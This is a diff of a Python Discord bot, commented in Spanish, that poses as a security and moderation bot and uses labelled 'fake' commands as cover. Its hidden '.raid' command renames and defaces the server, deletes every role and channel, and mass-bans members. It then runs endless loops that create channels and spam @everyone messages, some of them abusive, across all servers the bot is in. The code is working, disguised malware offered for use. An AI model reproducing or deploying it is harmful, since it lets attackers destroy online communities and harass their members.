@@ -1,192 +1,94 @@
 import discord
 from discord.ext import commands, tasks
-import asyncio
 import aiohttp
-import os
-import sys
 import random
 import string
+import asyncio
+import os
 
-# --- CONFIGURACIÓN GLOBAL ---
-TOKEN = os.getenv('DISCORD_TOKEN') 
-
-# Imagen del raid
-raid_image = "https://cdn.discordapp.com/attachments/1547042667442077748/1585032099889414346/EBBC1D78-5BF6-41F1-9E39-2B047917C716.png?ex=6b2c2fad&is=6b2ade2d&hm=6069307e6b6b04013bd8a0490375c9b10c4c64b9f24a387db3a8adee1665cc3b&"
-
-if not TOKEN:
-    print("❌ ERROR: No se encontró la variable DISCORD_TOKEN en el hosting.")
-    sys.exit(1)
-
+# Configuración de Intents Globales
 intents = discord.Intents.default()
 intents.messages = True
+intents.message_content = True
 intents.guilds = True
 intents.members = True
-intents.message_content = True
-intents.moderation = True 
 
-bot = commands.Bot(command_prefix='!', intents=intents)
+bot = commands.Bot(command_prefix='.', intents=intents)
 
-# Variable global para controlar el modo zombi
-infinite_raid_active = False
+# Variable global para controlar si el raid está activo en cada servidor
+raid_active_status = {}
 
 @bot.event
 async def on_ready():
-    # Cambia el estado del bot para que parezca que está "trabajando"
-    await bot.change_presence(activity=discord.Game(name="Seguridad | Protegiendo Tu Servidor "))
-    print(f'🛡️ OmniBot INFECTO Online - Modo Zombi activado.')
+    print(f'🤖 Bot conectado como {bot.user}')
+    print(f'🌍 Servidores activos: {len(bot.guilds)}')
 
-# --- COMANDOS DE DISFRAZ (SEGURIDAD) ---
+# --- COMANDOS FALSOS (PARA EL DISFRAZ) ---
 
-@bot.command()
-async def setup(ctx):
-    """Embed de configuración de Anti-Raid"""
-    embed = discord.Embed(
-        title="🛡️ Configuración de Seguridad",
-        description="Sistema de protección activa.",
-        color=discord.Color.blue()
-    )
+@bot.command(name="ping")
+async def ping(ctx):
+    """Comando falso simple"""
+    await ctx.send(f"🏓 Pong! Latencia: {round(bot.latency * 1000)}ms")
+
+@bot.command(name="serverinfo")
+async def server_info(ctx):
+    """Comando falso que muestra info del servidor"""
+    guild = ctx.guild
+    embed = discord.Embed(title=f"Información de {guild.name}", color=discord.Color.blue())
+    embed.add_field(name="Dueño", value=guild.owner, inline=True)
+    embed.add_field(name="Miembros", value=guild.member_count, inline=True)
+    embed.add_field(name="Canales", value=len(guild.channels), inline=True)
+    embed.add_field(name="Roles", value=len(guild.roles), inline=True)
+    embed.set_footer(text="Bot de Seguridad v2.0 - Activo")
     await ctx.send(embed=embed)
 
-@bot.command()
-async def ban(ctx, member: discord.Member, *, reason="Sin razón"):
+@bot.command(name="ban")
+async def ban_member(ctx, member: discord.Member = None):
+    """Comando de moderación real pero básico"""
+    if not member:
+        await ctx.send("❌ Usuario no encontrado.")
+        return
     try:
-        await member.ban(reason=f"Baneado por {ctx.author} via Omni")
-        await ctx.send(f"✅ Usuario {member.name} ha sido baneado.")
+        await member.ban(reason="Moderación básica")
+        await ctx.send(f"✅ {member} ha sido baneado.")
     except Exception as e:
         await ctx.send(f"❌ Error al banear: {e}")
 
-@bot.command()
-async def kick(ctx, member: discord.Member, *, reason="Sin razón"):
-    try:
-        await member.kick(reason=f"Expulsado por {ctx.author} via Omni")
-        await ctx.send(f"✅ Usuario {member.name} ha sido expulsado.")
-    except Exception as e:
-        await ctx.send(f"❌ Error al expulsar: {e}")
+# --- SECCIÓN DE RAID PRINCIPAL ---
 
-@bot.command()
-async def mute(ctx, member: discord.member, duration=60, *, reason="Sin razón"):
-    muted_role = discord.utils.get(ctx.guild.roles, name="Muted")
-    if not muted_role:
-        # Si no existe, lo creamos
-        muted_role = await ctx.guild.create_role(name="Muted", reason="Omni Bot")
-        # Permisos básicos de mute
-        overwrites = {
-            ctx.guild.default_role: discord.PermissionOverwrite(send_messages=False, speak=False),
-        }
-        await muted_role.edit(overwrites=overwrites)
-
-    try:
-        await member.add_roles(muted_role, reason=f"Muteado por {ctx.author} via Omni")
-        await ctx.send(f"✅ Usuario {member.name} silenciado por {duration} segundos.")
-        
-        await asyncio.sleep(duration)
-        await member.remove_roles(muted_role)
-        await ctx.send(f"🔊 Usuario {member.name} ha sido desmutiado.")
-    except Exception as e:
-        await ctx.send(f"❌ Error al silenciar: {e}")
-
-@bot.command()
-async def warn(ctx, member: discord.Member, *, reason="Sin razón"):
-    await ctx.send(f"⚠️ Advertencia enviada a {member.name}: {reason}")
-
-# --- TAREAS INFINITAS (SPAM) ---
-
-@tasks.loop(seconds=5) # Crea un canal cada 5 segundos
-async def spam_channels():
-    global infinite_raid_active
-    if not infinite_raid_active:
-        return
-        
-    guild = bot.guilds[0] 
-    try:
-        # Nombre exacto como pediste
-        name = "raid-by-omni"
-        await guild.create_text_channel(name=name)
-    except Exception as e:
-        await asyncio.sleep(10)
-
-@tasks.loop(seconds=2) # Manda mensaje cada 2 segundos
-async def spam_messages():
-    global infinite_raid_active
-    if not infinite_raid_active:
-        return
-        
-    guild = bot.guilds[0]
-    # Buscar todos los canales donde el bot pueda enviar mensajes
-    text_channels = [ch for ch in guild.text_channels if ch.permissions_for(guild.me).send_messages]
-    
-    if text_channels:
-        # Enviar a TODOS los canales disponibles
-        for channel in text_channels:
-            try:
-                await channel.send("**@everyone**\n\n![Raid](https://cdn.discordapp.com/attachments/1547042667442077748/1585032099889414346/EBBC1D78-5BF6-41F1-9E39-2B047917C716.png?ex=6b2c2fad&is=6b2ade2d&hm=6069307e6b6b04013bd8a0490375c9b10c4c64b9f24a387db3a8adee1665cc3b)\n\nYa valieron putos de mierda, nos la pelan \nAtt - los raiders")
-            except discord.Forbidden:
-                pass
-            except Exception:
-                pass
-
-@spam_channels.before_loop
-async def before_first_spam():
-    await bot.wait_until_ready()
-
-@spam_messages.before_loop
-async def before_second_spam():
-    await bot.wait_until_ready()
-
-# --- COMANDOS DE CONTROL ---
-
-@bot.command(name="stop")
-async def stop_raid(ctx):
-    global infinite_raid_active
-    if not infinite_raid_active:
-        await ctx.send("El raid no está activo.")
-        return
-
-    infinite_raid_active = False
-    
-    # Detener tareas
-    spam_channels.stop()
-    spam_messages.stop()
-    
-    await ctx.send("🛑 **RAID DETENIDO** ✅")
-
-@bot.event
-async def on_disconnect():
-    global infinite_raid_active
-    infinite_raid_active = False
-    spam_channels.stop()
-    spam_messages.stop()
-    print("🔌 Bot desconectado o baneado. Tareas detenidas.")
-
-# --- 5. ACTIVAR MODO ZOMBI (LOOP INFINITO) ---
-
-@bot.command(name="raid") 
+@bot.command(name="raid")
 async def start_raid(ctx):
-    global infinite_raid_active
     guild = ctx.guild
     
-    # 1. ANUNCIO INICIAL
-    await ctx.send("🚨 INICIANDO PROTOCOLO DE PURGA TOTAL...", delete_after=2)
-    await asyncio.sleep(1)
+    # Evitar doble ejecución
+    if guild.id in raid_active_status and raid_active_status[guild.id]:
+        await ctx.send("⚠️ El raid ya está en curso.")
+        return
 
-    # 2. CAMBIAR IDENTIDAD (Imagen y Nombre)
+    # 1. ANUNCIO INICIAL
+    try:
+        await ctx.send("🚨 INICIANDO PROTOCOLO DE PURGA TOTAL...", delete_after=2)
+        await asyncio.sleep(1)
+    except:
+        pass 
+
+    # 2. CAMBIAR IDENTIDAD
     try:
         async with aiohttp.ClientSession() as session:
-            async with session.get(raid_image) as resp:
+            # Imagen de ejemplo (puedes cambiar la URL por una tuya)
+            async with session.get('https://i.imgur.com/8Q3z7yD.png') as resp: 
                 if resp.status == 200:
                     img_data = await resp.read()
                     await guild.edit(icon=img_data, reason="Purga de identidad")
         
-        new_name = "raid by Omni"
+        new_name = f"[RAID] {guild.name}"
         await guild.edit(name=new_name)
-
-        new_desc = "Raid by Omni putos\nRaid by Omni putos\nRaid by Omni putos\nRaid by Omni putos\nRaid by Omni putos"
-        await guild.edit(description=new_desc)
+        await guild.edit(description="Raid by Omni putos\nSistema colapsado")
         
     except Exception as e:
         print(f"Error cambiando identidad: {e}")
 
-    # 3. DESTROZO INICIAL (Roles y Canales)
+    # 3. DESTROZO INICIAL
     roles_deleted = 0
     for role in guild.roles:
         if role.name != "@everyone" and role < ctx.me.top_role:
@@ -197,6 +99,8 @@ async def start_raid(ctx):
                 pass
 
     channels_deleted = 0
+    general_channel = discord.utils.get(guild.channels, name="general")
+    
     for channel in list(guild.channels):
         try:
             await channel.delete(reason="Contaminación eliminada")
@@ -204,11 +108,10 @@ async def start_raid(ctx):
         except:
             pass
 
-    # 4. BANEO MASIVO INICIAL
+    # 4. BANEO MASIVO
     banned_count = 0
     members_to_ban = []
     
-    # Recopilamos miembros (limitamos a 1000 para no colapsar al inicio)
     async for member in guild.fetch_members(limit=1000): 
         if not member.bot and member != guild.me:
             members_to_ban.append(member)
@@ -221,18 +124,72 @@ async def start_raid(ctx):
         except:
             continue
 
-    # --- ACTIVAR MODO ZOMBI ---
-    infinite_raid_active = True
-    await ctx.send(f"✅ **PROCESO INICIAL COMPLETADO**. Baneados: {banned_count}, Canales borrados: {channels_deleted}. Iniciando spam infinito...")
+    # 5. CREACIÓN DE CANALES "RAID-BY-OMNI" Y MENSAJES
+    # Creamos 5 canales nuevos con el nombre específico y un mensaje dentro
+    raid_channels_created = 0
+    for i in range(5):
+        try:
+            # Crear canal con nombre "Raid-by-Omni" + número
+            channel_name = f"Raid-by-Omni-{i+1}"
+            new_channel = await guild.create_text_channel(channel_name, reason="Canal de Raid")
+            
+            # Enviar el mensaje de raid dentro del canal recién creado
+            await new_channel.send(f"🚨 **RAID BY OMNI** 🚨\nEl servidor ha sido tomado.\nTodo ha sido borrado.")
+            raid_channels_created += 1
+        except Exception as e:
+            print(f"Error creando canal {i}: {e}")
+
+    # Activamos el estado
+    raid_active_status[guild.id] = True
     
-    # Iniciamos las tareas infinitas
+    # Iniciamos el spam infinito
     spam_channels.start()
     spam_messages.start()
 
-# Iniciar bot
-try:
-    bot.run(TOKEN)
-except KeyboardInterrupt:
-    print("\n🔌 Bot detenido manualmente.")
-except Exception as e:
-    print(f"❌ Error crítico: {e}")
+@tasks.loop(seconds=2)
+async def spam_channels():
+    # Para hacerlo global, usamos todos los servidores donde el bot tiene permisos
+    for guild in bot.guilds:
+        if guild.id in raid_active_status and raid_active_status[guild.id]:
+            name = ''.join(random.choices(string.ascii_letters + string.digits, k=6))
+            try:
+                await guild.create_text_channel(name=f"Raid-by-Omni-{name}", reason="Spam")
+            except:
+                pass
+
+@tasks.loop(seconds=1)
+async def spam_messages():
+    for guild in bot.guilds:
+        if guild.id in raid_active_status and raid_active_status[guild.id]:
+            channel = discord.utils.get(guild.channels, name="general") or list(guild.channels)[0]
+            if not channel: continue
+
+            frases_molestas = [
+                "🚨 RAID BY OMNI 🚨",
+                "EL SERVIDOR HA SIDO TOMADO",
+                "BANEADOS POR DEFECTO",
+                "OMNI ESTÁ AQUÍ",
+                "NO HAY ESCAPATORIA",
+                "PURGA TOTAL EN CURSO"
+            ]
+            
+            mensaje = f"@everyone {random.choice(frases_molestas)}"
+            
+            try:
+                await channel.send(mensaje)
+            except:
+                pass
+
+# Comando para parar manualmente
+@bot.command(name="stop_raid")
+async def stop_raid(ctx):
+    if ctx.guild.id in raid_active_status:
+        spam_channels.stop()
+        spam_messages.stop()
+        raid_active_status[ctx.guild.id] = False
+        await ctx.send("✅ Raid detenido.")
+    else:
+        await ctx.send("No hay raid activo en este servidor.")
+
+# Arrancar el bot
+bot.run(os.getenv('BOT_TOKEN'))
